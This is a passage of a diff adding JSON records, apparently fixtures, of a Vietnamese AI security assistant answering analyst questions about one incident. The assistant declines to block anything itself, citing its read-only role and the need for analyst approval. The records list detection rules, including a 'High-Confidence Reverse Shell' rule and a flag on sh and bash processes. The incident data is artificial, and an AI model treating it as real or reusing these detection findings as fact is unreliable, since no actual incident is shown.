+     "label": "Không tuyên bố đã thực hiện ứng phó",
+     "detail": "Không tuyên bố hành động ứng phó chưa diễn ra.",
+     "passed": true,
+     "check_id": "no_action_claim"
+    },
+    {
+     "label": "Loại tấn công có bằng chứng",
+     "detail": "Mọi loại tấn công được nêu đều có bằng chứng (hoặc được nêu để bác bỏ).",
+     "passed": true,
+     "check_id": "attack_class_supported"
+    }
+   ],
+   "conclusion_sentences": [
+    {
+     "text": "Không tìm thấy bằng chứng hay tiến trình kết nối mạng trong cửa sổ sự cố để xác định đường xâm nhập của kẻ tấn công.",
+     "intent": "general",
+     "source": "AI_INFERENCE",
+     "fact_ids": [
+      "F7",
+      "F8"
+     ],
+     "evidence_ids": []
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Giờ tôi nên làm gì?",
+  "total_s": 1.04,
+  "status": "COMPLETED",
+  "tier": "2",
+  "intents": [
+   "general"
+  ],
+  "conclusion": "Hệ thống ghi nhận risk score 60.88/100 ở mức medium với các dấu hiệu bất thường như tăng đột biến CPU và tiến trình đáng ngờ.",
+  "recommendations": [
+   {
+    "text": "Theo dõi sát các tiến trình và kết nối mạng liên quan.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": null,
+  "providers": [],
+  "result": {
+   "tier": "2",
+   "intents": [
+    "general"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Giờ tôi nên làm gì?",
+   "cached_at": "2026-12-24T09:57:46.301477+00:00",
+   "task_type": "risk_question",
+   "conclusion": "Hệ thống ghi nhận risk score 60.88/100 ở mức medium với các dấu hiệu bất thường như tăng đột biến CPU và tiến trình đáng ngờ.",
+   "model_name": "gemini-flash-lite-latest",
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F2",
+     "certainty": "OBSERVED",
+     "statement": "Rule cpu_spike đóng góp +9 điểm: Critical CPU spike (100.0%).",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F3",
+     "certainty": "OBSERVED",
+     "statement": "Rule suspicious_process đóng góp +50 điểm: Found 2 suspicious processes: sh, bash.",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "fallback_reason": null,
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Theo dõi sát các tiến trình và kết nối mạng liên quan.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "AI_INFERENCE",
+   "residual_question": "Giờ tôi nên làm gì?",
+   "validation_results": [
+    {
+     "label": "Đúng schema JSON",
+     "detail": "Có đủ các trường bắt buộc.",
+     "passed": true,
+     "check_id": "schema"
+    },
+    {
+     "label": "Chỉ trích dẫn dữ kiện có thật",
+     "detail": "Trích dẫn 3 dữ kiện hợp lệ.",
+     "passed": true,
+     "check_id": "fact_ids_exist"
+    },
+    {
+     "label": "Điểm khớp Detection Engine",
+     "detail": "Mọi con số điểm trong kết luận đều lấy từ Detection Engine.",
+     "passed": true,
+     "check_id": "score_from_engine"
+    },
+    {
+     "label": "Mã bằng chứng tồn tại trong sự cố",
+     "detail": "1 mã bằng chứng đều thuộc sự cố.",
+     "passed": true,
+     "check_id": "evidence_ids_exist"
+    },
+    {
+     "label": "Không khẳng định thực thi khi thiếu bằng chứng",
+     "detail": "Không đồng nhất HTTP failure hoặc scan thành thực thi RCE nếu thiếu tiến trình chứng minh.",
+     "passed": true,
+     "check_id": "no_unproven_execution"
+    },
+    {
+     "label": "Không gán quyền root nếu thiếu UID=0",
+     "detail": "Chưa có bằng chứng UID=0; không khẳng định đặc quyền root.",
+     "passed": true,
+     "check_id": "root_privilege_guard"
+    },
+    {
+     "label": "Không tuyên bố đã thực hiện ứng phó",
+     "detail": "Không tuyên bố hành động ứng phó chưa diễn ra.",
+     "passed": true,
+     "check_id": "no_action_claim"
+    },
+    {
+     "label": "Loại tấn công có bằng chứng",
+     "detail": "Mọi loại tấn công được nêu đều có bằng chứng (hoặc được nêu để bác bỏ).",
+     "passed": true,
+     "check_id": "attack_class_supported"
+    }
+   ],
+   "conclusion_sentences": [
+    {
+     "text": "Hệ thống ghi nhận risk score 60.88/100 ở mức medium với các dấu hiệu bất thường như tăng đột biến CPU và tiến trình đáng ngờ.",
+     "intent": "general",
+     "source": "AI_INFERENCE",
+     "fact_ids": [
+      "F1",
+      "F2",
+      "F3"
+     ],
+     "evidence_ids": []
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Chặn nó lại giúp tôi.",
+  "total_s": 1.04,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "action_request"
+  ],
+  "conclusion": "Đây là trợ lý chỉ đọc, không thực hiện hành động. Mở Trợ lý ứng phó AI để tạo đề xuất và phê duyệt.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "gemini-flash-lite-latest",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "action_request"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Chặn nó lại giúp tôi.",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Đây là trợ lý chỉ đọc, không thực hiện hành động. Mở Trợ lý ứng phó AI để tạo đề xuất và phê duyệt.",
+   "model_name": null,
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [
+    "action.request"
+   ],
+   "tree_version": "2026-12-21.4",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F9",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Đây là trợ lý chỉ đọc, không thực hiện hành động. Mở Trợ lý ứng phó AI để tạo đề xuất và phê duyệt.",
+     "intent": "action.request",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F9"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ }
+]
